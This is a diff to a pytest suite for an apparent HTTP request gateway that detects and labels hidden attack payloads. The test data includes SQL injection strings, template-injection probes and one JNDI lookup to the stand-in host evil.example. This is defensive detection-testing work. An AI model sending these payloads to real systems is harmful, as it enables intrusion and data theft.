@@ -10,6 +10,7 @@ import pytest
 from gate_helpers import FakeServer, GateFactory, client_for, events_of
 
 from tokiwa import payload_shapes
+from tokiwa.gate import capture
 
 LABEL = payload_shapes.HIDDEN_SIGNALS_LABEL
 
@@ -75,6 +76,37 @@ async def test_payload_in_cookie_is_labelled(make_gate: GateFactory, fake_server
     assert ("sqli", "header:cookie") in payload_shapes.parse_label(event["labels"][LABEL])
 
 
+async def test_payload_behind_as_many_headers_as_a_web_server_takes_is_labelled(
+    make_gate: GateFactory, fake_server: FakeServer
+) -> None:
+    """Apache's defaults (100 lines of 8190 bytes): the last line is not in the event, and still classified."""
+    headers = [(f"x-pad-{i}", "a" * 8000) for i in range(90)] + [("x-last", "1' OR 1=1--")]
+    event = await _event(make_gate, fake_server, method="GET", url="/", headers=headers)
+    assert "x-last" not in event["http"]["headers"]
+    assert ("sqli", "header:x-last") in payload_shapes.parse_label(event["labels"][LABEL])
+
+
+async def test_hidden_header_text_is_searched_up_to_a_limit(
+    make_gate: GateFactory, fake_server: FakeServer, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """One value was always cut, a hundred of them were not: megabytes of headers held the Gate for a second."""
+    limit = 100_000
+    monkeypatch.setattr(capture, "MAX_HIDDEN_HEADER_CHARS", limit)
+    searched: list[int] = []
+    real = payload_shapes.hidden_classes
+
+    def spy(raw: str | None, shown: str | None) -> set[str]:
+        if raw and raw != shown:
+            searched.append(min(len(raw), payload_shapes.MAX_SCAN_CHARS))
+        return real(raw, shown)
+
+    monkeypatch.setattr(payload_shapes, "hidden_classes", spy)
+    # 95 names, of which 64 minus the client's own are in the event: these are past them, so all of their text is hidden.
+    headers = [(f"x-pad-{i}", "a" * 9000) for i in range(95)]
+    await _event(make_gate, fake_server, method="GET", url="/", headers=headers)
+    assert limit <= sum(searched) < limit + 9000
+
+
 async def test_payload_padded_past_the_capture_limit(make_gate: GateFactory, fake_server: FakeServer) -> None:
     """A payload in the middle of a body larger than capture_body_bytes + capture_tail_chars is only classified."""
     body = "a=" + "x" * 20_000 + "&b=${jndi:ldap://evil.example/a}&c=" + "y" * 6000
@@ -126,6 +158,44 @@ async def test_benign_masked_values_are_not_labelled(make_gate: GateFactory, fak
         headers={"Cookie": "sid=s%3Aabcdef.0123456789", "Authorization": "Bearer eyJabc.def.ghi"},
     )
     assert LABEL not in event["labels"]
+
+
+@pytest.mark.parametrize(
+    "payload",
+    [
+        "1 AND 1=2",
+        "1 or (1=1)",
+        "1 AND (SELECT 1 FROM information_schema.tables LIMIT 1)=1",
+        "(select password from users where id=1)",
+        "(SELECT version())",
+        "( select * from t)",
+    ],
+)
+def test_sql_without_a_quote(payload: str) -> None:
+    """A number in the query needs no quote to break out of. Found by naming fields (ADR-0011 S2) on the CI data set."""
+    assert payload_shapes.classify(payload) == {"sqli"}
+
+
+@pytest.mark.parametrize("payload", ["${7*7}", "a${ 7 * 7 }b", "%24%7B7%2A7%7D"])
+def test_the_usual_template_probe(payload: str) -> None:
+    assert payload_shapes.classify(payload) == {"template"}
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "(select an item from the list)",
+        "Please (select one from the list) and send",
+        "rooms 3 and 4 = free",
+        "size and 10=10mm",
+        "a and b = c",
+        "${user.name}",
+        "${PRICE}",
+        "costs $7*7",
+    ],
+)
+def test_ordinary_text_is_not_classified(text: str) -> None:
+    assert payload_shapes.classify(text) == set()
 
 
 def test_classifier_and_label_round_trip() -> None:
